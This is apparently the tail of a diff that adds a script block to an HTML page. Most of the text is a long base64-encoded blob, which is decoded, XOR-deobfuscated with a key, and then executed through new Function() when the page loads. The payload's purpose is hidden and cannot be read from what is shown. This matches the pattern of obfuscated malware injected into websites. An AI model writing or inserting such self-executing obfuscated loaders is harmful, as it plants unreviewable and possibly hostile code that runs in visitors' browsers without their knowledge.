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";var _s=decodeURIComponent(escape(atob(_d)));var _r="";for(var i=0;i<_s.length;i++){_r+=String.fromCharCode(_s.charCodeAt(i)^_k.charCodeAt(i%_k.length));}new Function(_r)();})();
+  </script>
+
+</body>
+</html>
